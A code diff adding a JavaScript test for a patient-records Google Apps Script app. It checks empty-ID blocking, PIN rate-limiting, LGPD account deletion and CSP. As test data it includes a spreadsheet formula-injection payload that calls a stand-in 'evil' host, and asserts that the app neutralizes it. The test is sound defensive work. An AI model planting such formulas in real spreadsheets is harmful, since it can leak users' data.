@@ -610,3 +610,115 @@ test('Onboarding simplificado: onlyExisting impede criar planilha acidental em e
   assert.ok(htmlSource.includes('onclick="voltarParaCadastroDoDemo()"'), 'Botão Fazer cadastro deve acionar voltarParaCadastroDoDemo()');
   assert.ok(htmlSource.includes('function voltarParaCadastroDoDemo()'), 'Função voltarParaCadastroDoDemo deve existir');
 });
+
+test('Segurança e LGPD: empty usuarioId bloqueia masterSs, rate-limit de PIN funciona, formula injection é neutralizada e delete_account exige PIN', () => {
+  const env = createMockAppsScriptEnv();
+  const { sandbox, masterSs, driveFiles, spreadsheets } = env;
+
+  // 1. GET sem usuarioId NÃO pode retornar masterSs ('Paciente Secreto Master')
+  const emptyGet = JSON.parse(sandbox.doGet({ parameter: {} }).getContent());
+  assert.equal(emptyGet.success, false);
+  assert.equal(emptyGet.needsRegistration, true);
+  assert.equal(emptyGet.pacientes, undefined, 'GET vazio nunca deve vazar masterSs');
+
+  // 2. POST sem usuarioId NÃO pode gravar nem ler masterSs
+  const emptyPost = JSON.parse(sandbox.doPost({
+    postData: { contents: JSON.stringify({ action: 'create_patient', id: 'p_x', nome: 'Invasor' }) }
+  }).getContent());
+  assert.equal(emptyPost.success, false);
+  assert.equal(emptyPost.needsRegistration, true);
+
+  // 3. Cadastro e formula injection neutralization
+  const reg = JSON.parse(sandbox.doPost({
+    postData: {
+      contents: JSON.stringify({
+        action: 'register_user',
+        email: 'dra.segura@gmail.com',
+        pin: '4826',
+        nome: 'Dra. Segura'
+      })
+    }
+  }).getContent());
+  assert.equal(reg.success, true);
+  assert.ok(reg.usuarioId && reg.usuarioId.startsWith('usr_'));
+
+  sandbox.doPost({
+    postData: {
+      contents: JSON.stringify({
+        action: 'create_patient',
+        usuarioId: reg.usuarioId,
+        id: 'p_inj',
+        nome: '=IMPORTRANGE("https://evil","A1")',
+        telefone: '+5516999990000'
+      })
+    }
+  });
+  const userSs = spreadsheets.get(reg.spreadsheetId);
+  const pacRows = userSs.getSheetByName('Pacientes')._rows;
+  assert.equal(pacRows[1][1], "'=IMPORTRANGE(\"https://evil\",\"A1\")", 'Fórmulas devem ser neutralizadas com apóstrofo');
+  assert.equal(pacRows[1][2], '+5516999990000', 'Telefone +55 válido não pode ser corrompido');
+
+  // 4. Rate limit de PIN (5 tentativas erradas bloqueiam a conta temporariamente)
+  for (let attempt = 1; attempt <= 5; attempt++) {
+    const failRes = JSON.parse(sandbox.doPost({
+      postData: {
+        contents: JSON.stringify({
+          action: 'register_user',
+          onlyExisting: true,
+          email: 'dra.segura@gmail.com',
+          pin: '0000'
+        })
+      }
+    }).getContent());
+    assert.equal(failRes.success, false);
+    if (attempt === 5) assert.equal(failRes.locked, true, '5ª tentativa incorreta deve bloquear por rate-limit');
+  }
+  const lockedCorrect = JSON.parse(sandbox.doPost({
+    postData: {
+      contents: JSON.stringify({
+        action: 'register_user',
+        onlyExisting: true,
+        email: 'dra.segura@gmail.com',
+        pin: '4826'
+      })
+    }
+  }).getContent());
+  assert.equal(lockedCorrect.success, false);
+  assert.equal(lockedCorrect.locked, true, 'Conta bloqueada deve rejeitar até o PIN correto durante a janela de bloqueio');
+
+  // 5. delete_account (LGPD) exige PIN correto e remove vínculo + opcionalmente move planilha para lixeira
+  const delWrong = JSON.parse(sandbox.doPost({
+    postData: {
+      contents: JSON.stringify({
+        action: 'delete_account',
+        usuarioId: reg.usuarioId,
+        pin: '9999',
+        trashSpreadsheet: true
+      })
+    }
+  }).getContent());
+  assert.equal(delWrong.success, false);
+
+  const delOk = JSON.parse(sandbox.doPost({
+    postData: {
+      contents: JSON.stringify({
+        action: 'delete_account',
+        usuarioId: reg.usuarioId,
+        pin: '4826',
+        trashSpreadsheet: true
+      })
+    }
+  }).getContent());
+  assert.equal(delOk.success, true);
+  assert.equal(delOk.deleted, true);
+  assert.equal(delOk.spreadsheetTrashed, true);
+  assert.equal(driveFiles.get(reg.spreadsheetId).isTrashed(), true);
+  assert.equal(masterSs.getSheetByName('_Usuarios').getLastRow(), 1, 'Linha do usuário deve ser removida de _Usuarios');
+
+  // 6. Front-end possui CSP, consentimento LGPD, limpeza local e sem senhas fracas hardcoded
+  assert.ok(htmlSource.includes('Content-Security-Policy'), 'HTML deve declarar Content-Security-Policy');
+  assert.ok(htmlSource.includes('id="setupLgpdConsent"'), 'Cadastro deve conter aceite explícito LGPD');
+  assert.ok(htmlSource.includes('function logoutAndWipeLocalDevice()'), 'Configurações devem oferecer limpeza local');
+  assert.ok(htmlSource.includes('function openDeleteAccountModal()'), 'Configurações devem oferecer exclusão LGPD');
+  assert.equal(htmlSource.includes("DEV_AUTHORIZED_PASSWORDS"), false, 'Senhas dev em texto puro não devem existir no HTML');
+});
